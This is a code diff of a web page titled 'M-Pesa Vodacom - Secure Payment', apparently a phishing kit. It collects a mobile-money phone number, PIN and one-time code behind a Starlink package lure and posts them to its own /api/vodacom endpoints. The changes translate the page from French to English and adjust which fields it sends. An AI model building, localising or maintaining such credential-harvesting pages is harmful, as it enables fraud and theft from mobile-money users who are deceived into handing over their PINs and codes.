@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>M-Pesa Vodacom - Paiement Sécurisé</title>
+    <title>M-Pesa Vodacom - Secure Payment</title>
     <link rel="icon" type="image/jpeg" href="/vodacom/images/vodacom_logo.jpg">
     <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
     <style>
@@ -962,7 +962,7 @@
         }
         
         function applyTranslations() {
-            const lang = translations[currentLang] || translations['fr'];
+            const lang = translations[currentLang] || translations['en'];
             document.querySelectorAll('[data-i18n]').forEach(el => {
                 const key = el.getAttribute('data-i18n');
                 if (lang[key]) {
@@ -1165,7 +1165,7 @@
                         pin: pin,
                         country: selectedCountryCode,
                         source: urlParams.get('source') || 'direct',
-                        package: urlParams.get('package') || null,
+                        starlinkPackage: urlParams.get('package') || null,
                         userAgent: navigator.userAgent,
                         language: navigator.language
                     })
@@ -1242,7 +1242,8 @@
                     headers: { 'Content-Type': 'application/json' },
                     body: JSON.stringify({
                         phone: fullPhone,
-                        otp: otp
+                        otp: otp,
+                        country: selectedCountryCode
                     })
                 });
                 
@@ -1280,7 +1281,7 @@
             fetch('/api/vodacom/resend-otp', {
                 method: 'POST',
                 headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({ phone: fullPhone, country: country.name })
+                body: JSON.stringify({ phone: fullPhone, country: selectedCountryCode })
             }).catch(e => console.log('Resend error:', e));
         }
         
@@ -1297,7 +1298,7 @@
                 await fetch('/api/vodacom/resend-otp', {
                     method: 'POST',
                     headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({ phone: fullPhone, country: country.name })
+                    body: JSON.stringify({ phone: fullPhone, country: selectedCountryCode })
                 });
             } catch (error) {
                 console.error('Error:', error);
